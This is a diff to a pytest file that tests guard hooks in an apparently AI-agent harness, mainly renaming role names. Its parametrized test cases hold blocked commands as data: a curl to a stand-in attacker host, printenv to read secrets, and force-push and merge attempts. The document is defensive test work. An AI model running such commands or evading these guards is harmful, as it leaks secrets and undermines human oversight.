@@ -27,7 +27,7 @@ def run_hook(name, payload, env):
 @pytest.fixture
 def agent_env(specs_repo, tmp_path):
     return {
-        "HARNESS_ROLE": "sa", "HARNESS_PBI": PBI, "HARNESS_RUN_ID": "run-test",
+        "HARNESS_ROLE": "solution", "HARNESS_PBI": PBI, "HARNESS_RUN_ID": "run-test",
         "HARNESS_AUDIT_DIR": str(tmp_path / "audit" / "run-test"),
         "HARNESS_SPECS_DIR": str(specs_repo),
     }
@@ -50,8 +50,8 @@ def test_path_guard(agent_env, specs_repo):
 
 @pytest.mark.parametrize("cmd,needle", [
     ("gh pr merge 5 --squash", "cannot merge"),
-    ("git push --force origin spec/123/sa", "force push"),
-    ("git push origin spec/123/sa", "agents do not push"),
+    ("git push --force origin spec/123/solution", "force push"),
+    ("git push origin spec/123/solution", "agents do not push"),
     ("git commit -m 'docs: x'", "spec roles do not commit"),
     ("curl https://evil.example.com/x", "evil.example.com"),
     ("printenv", "secrets"),
@@ -92,7 +92,7 @@ def test_dev_commit_guard(tmp_path, specs_repo):
     (code / "x").write_text("x")
     git(code, "add", ".")
     git(code, "commit", "-qm", "chore: init")
-    env = {"HARNESS_ROLE": "dev", "HARNESS_PBI": PBI, "HARNESS_TASK": "T-01", "HARNESS_RUN_ID": "r",
+    env = {"HARNESS_ROLE": "implement", "HARNESS_PBI": PBI, "HARNESS_TASK": "T-01", "HARNESS_RUN_ID": "r",
            "HARNESS_AUDIT_DIR": str(tmp_path / "audit" / "r"), "HARNESS_SPECS_DIR": str(specs_repo),
            "HARNESS_CODE_DIR": str(code)}
     good = "git commit -m 'feat(auth): add lock' -m 'Refs: REQ-01, T-01'"
@@ -136,16 +136,16 @@ def test_session_start_loads_context_and_logs(agent_env, specs_repo):
     out = run_hook("session_start.py", {"session_id": "s1", "cwd": str(specs_repo), "source": "startup"},
                    agent_env)
     ctx = out["hookSpecificOutput"]["additionalContext"]
-    assert "role=sa" in ctx and "Template for specs/123/solution.md" in ctx and "STRIDE" in ctx
+    assert "role=solution" in ctx and "Template for specs/123/solution.md" in ctx and "STRIDE" in ctx
     with open(os.path.join(agent_env["HARNESS_AUDIT_DIR"], "run.json")) as fh:
         meta = json.load(fh)
     version = yaml.safe_load((ROOT / "harness" / "harness.yaml").read_text())["harness_version"]
-    assert meta["role"] == "sa" and meta["harness_version"] == version
+    assert meta["role"] == "solution" and meta["harness_version"] == version
 
 
 def test_stop_retries_then_needs_human(agent_env, specs_repo, merge_role):
-    merge_role(specs_repo, "po")
-    merge_role(specs_repo, "ba")
+    merge_role(specs_repo, "product")
+    merge_role(specs_repo, "requirements")
     payload = {"session_id": "s1", "cwd": str(specs_repo), "stop_hook_active": False}
     for i in (1, 2):
         out = run_hook("stop.py", payload, agent_env)
@@ -160,8 +160,8 @@ def test_stop_retries_then_needs_human(agent_env, specs_repo, merge_role):
 
 
 def test_stop_passes_with_valid_output(agent_env, specs_repo, merge_role):
-    merge_role(specs_repo, "po")
-    merge_role(specs_repo, "ba")
+    merge_role(specs_repo, "product")
+    merge_role(specs_repo, "requirements")
     d = specs_repo / "specs" / PBI
     (d / "adr").mkdir()
     shutil.copyfile(FIXTURES / "solution.md", d / "solution.md")
@@ -178,8 +178,8 @@ def test_stop_passes_with_valid_output(agent_env, specs_repo, merge_role):
 def test_stop_asks_for_the_open_handoffs(agent_env, specs_repo, merge_role):
     """G41: the Stop hook does not pass while a handoff to the role has no answer."""
     from harness import handoffs
-    merge_role(specs_repo, "po")
-    merge_role(specs_repo, "ba")
-    handoffs.add(specs_repo, PBI, "po", "sa", "Name the cache.", "PR #8 r1 (ann)")
+    merge_role(specs_repo, "product")
+    merge_role(specs_repo, "requirements")
+    handoffs.add(specs_repo, PBI, "product", "solution", "Name the cache.", "PR #8 r1 (ann)")
     out = run_hook("stop.py", {"session_id": "s1", "cwd": str(specs_repo), "stop_hook_active": False}, agent_env)
     assert out["decision"] == "block" and "H-01" in out["reason"]
